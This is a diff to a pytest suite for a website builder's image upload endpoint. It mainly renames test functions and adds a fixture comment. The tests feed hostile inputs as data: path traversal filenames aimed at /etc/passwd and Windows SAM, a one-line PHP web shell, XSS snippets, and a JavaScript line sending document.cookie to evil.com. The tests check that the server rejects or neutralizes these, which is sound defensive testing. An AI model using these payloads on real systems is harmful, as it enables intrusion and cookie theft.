@@ -97,6 +97,12 @@ ALLOWED_IMAGE_EXTENSIONS = {".png", ".jpg", ".gif", ".webp"}
 # ---------------------------------------------------------------------------
 # Fixtures
 # ---------------------------------------------------------------------------
+# NOTE: These fixtures are intentionally independent from tests/conftest.py.
+# conftest.py creates fixtures for tenant isolation tests. This file creates
+# its own minimal FastAPI app with only the website builder router. The
+# Organization, User, and OrganizationMember models match conftest.py — both
+# use the same SQLAlchemy models from app.models.sqlalchemy_models.
+# ---------------------------------------------------------------------------
 @pytest.fixture(scope="session")
 def test_engine():
     engine = create_engine(
@@ -228,7 +234,7 @@ class TestPathTraversalFilename:
     """Verify that path traversal sequences in uploaded filenames
     are neutralized by UUID-based filename generation."""
 
-    def test_directory_traversal_etc_passwd(self, client):
+    def test_traversal_etc_passwd(self, client):
         """../../etc/passwd filename is neutralized — stored as UUID.ext."""
         resp = _upload(client, filename="../../etc/passwd")
         assert resp.status_code == 200
@@ -238,7 +244,7 @@ class TestPathTraversalFilename:
         assert ".." not in data["filename"]
         assert "passwd" not in data["filename"]
 
-    def test_directory_traversal_backslash(self, client):
+    def test_traversal_backslash(self, client):
         """Windows-style backslash traversal neutralized."""
         resp = _upload(client, filename="..\\..\\Windows\\System32\\config\\SAM")
         assert resp.status_code == 200
@@ -246,7 +252,7 @@ class TestPathTraversalFilename:
         assert "\\" not in data["filename"]
         assert ".." not in data["filename"]
 
-    def test_directory_traversal_with_extension(self, client):
+    def test_traversal_with_extension(self, client):
         """Traversal with .png extension — only extension is preserved."""
         resp = _upload(client, filename="../../etc/shadow.png")
         assert resp.status_code == 200
@@ -265,7 +271,7 @@ class TestPathTraversalFilename:
             assert not data["filename"].endswith(".php"), \
                 "Null byte injection allowed .php extension through"
 
-    def test_url_encoded_traversal(self, client):
+    def test_traversal_url_encoded(self, client):
         """URL-encoded traversal (..%2f) in filename is neutralized."""
         resp = _upload(client, filename="..%2f..%2fetc%2fpasswd.png")
         assert resp.status_code == 200
@@ -282,7 +288,7 @@ class TestPathTraversalFilename:
         assert len(name_without_ext) == 32
         assert name_without_ext.isalnum()
 
-    def test_file_written_inside_upload_dir(self, client, upload_dir):
+    def test_file_inside_upload_dir(self, client, upload_dir):
         """Regardless of filename, file is written inside the upload directory."""
         resp = _upload(client, filename="../../../etc/cron.d/evil.png")
         assert resp.status_code == 200
@@ -299,7 +305,7 @@ class TestExtensionSafety:
     not from user-supplied filenames. A user sending filename 'evil.php'
     with content_type 'image/png' should get a .png file, not .php."""
 
-    def test_extension_derived_from_content_type_not_filename(self, client):
+    def test_ext_from_content_type_not_filename(self, client):
         """Extension should come from content-type, not user filename."""
         resp = _upload(client, filename="evil.php", content_type="image/png")
         assert resp.status_code == 200
@@ -309,7 +315,7 @@ class TestExtensionSafety:
         assert not data["filename"].endswith(".php"), \
             f"Dangerous .php extension stored on disk: {data['filename']}"
 
-    def test_double_extension_uses_safe_ext(self, client):
+    def test_double_ext_uses_safe_ext(self, client):
         """shell.png.php should not result in a .php file on disk."""
         resp = _upload(client, filename="shell.png.php", content_type="image/png")
         assert resp.status_code == 200
@@ -318,7 +324,7 @@ class TestExtensionSafety:
         assert ext in ALLOWED_IMAGE_EXTENSIONS, \
             f"Unsafe extension stored: {data['filename']} (expected one of {ALLOWED_IMAGE_EXTENSIONS})"
 
-    def test_executable_extension_blocked(self, client):
+    def test_executable_ext_blocked(self, client):
         """Filename with .exe extension should not store .exe on disk."""
         resp = _upload(client, filename="malware.exe", content_type="image/png")
         assert resp.status_code == 200
@@ -353,21 +359,21 @@ class TestContentTypeSpoofing:
     """Content-type is client-controlled. The server must validate actual
     file content (magic bytes), not just trust the declared content-type."""
 
-    def test_php_content_with_image_content_type(self, client):
+    def test_php_content_spoofed_as_image(self, client):
         """PHP payload disguised as image/png should be rejected."""
         php = b"<?php system($_GET['cmd']); ?>"
         resp = _upload(client, filename="image.png", content=php, content_type="image/png")
         assert resp.status_code == 400, \
             "PHP content accepted with spoofed image/png content-type — no magic byte validation"
 
-    def test_html_content_with_image_content_type(self, client):
+    def test_html_content_spoofed_as_image(self, client):
         """HTML disguised as image/jpeg should be rejected."""
         html = b"<html><body><script>alert(document.cookie)</script></body></html>"
         resp = _upload(client, filename="photo.jpg", content=html, content_type="image/jpeg")
         assert resp.status_code == 400, \
             "HTML content accepted with spoofed image/jpeg content-type — no magic byte validation"
 
-    def test_javascript_content_with_image_content_type(self, client):
+    def test_js_content_spoofed_as_image(self, client):
         """JavaScript disguised as image/gif should be rejected."""
         js = b"var x = new XMLHttpRequest(); x.open('GET', 'https://evil.com/steal?c=' + document.cookie);"
         resp = _upload(client, filename="anim.gif", content=js, content_type="image/gif")
@@ -392,7 +398,7 @@ class TestFileTypeValidation:
         assert resp.status_code == 400
         assert "Invalid file type" in resp.json()["detail"]
 
-    def test_rejected_content_type_javascript(self, client):
+    def test_rejected_content_type_js(self, client):
         """JavaScript files rejected."""
         resp = _upload(
             client,
@@ -445,7 +451,7 @@ class TestFileTypeValidation:
 class TestUploadInfoLeakage:
     """Upload responses should not expose internal server details."""
 
-    def test_response_does_not_leak_server_path(self, client):
+    def test_response_no_server_path(self, client):
         """Upload response should not expose internal server filesystem paths."""
         resp = _upload(client)
         assert resp.status_code == 200
@@ -453,7 +459,7 @@ class TestUploadInfoLeakage:
         assert "file_path" not in data, \
             f"Server filesystem path leaked in response: {data.get('file_path')}"
 
-    def test_alt_text_does_not_store_raw_xss_filename(self, client):
+    def test_alt_text_no_raw_xss(self, client):
         """Malicious filenames should not be stored raw in alt_text."""
         resp = _upload(client, filename="<script>alert(1)</script>.png")
         assert resp.status_code == 200
@@ -462,7 +468,7 @@ class TestUploadInfoLeakage:
             assert "<script>" not in data["alt_text"], \
                 f"XSS payload stored in alt_text from filename: {data['alt_text']}"
 
-    def test_upload_error_no_stack_trace(self, client):
+    def test_upload_error_no_trace(self, client):
         """Upload errors don't leak stack traces."""
         resp = _upload(
             client,
@@ -538,7 +544,7 @@ class TestUploadLimits:
 class TestUploadAuthorization:
     """Verify ownership checks on upload."""
 
-    def test_upload_to_nonexistent_website(self, client):
+    def test_upload_nonexistent_website(self, client):
         """Upload to non-existent website returns 404."""
         tc, _ = client
         resp = tc.post(
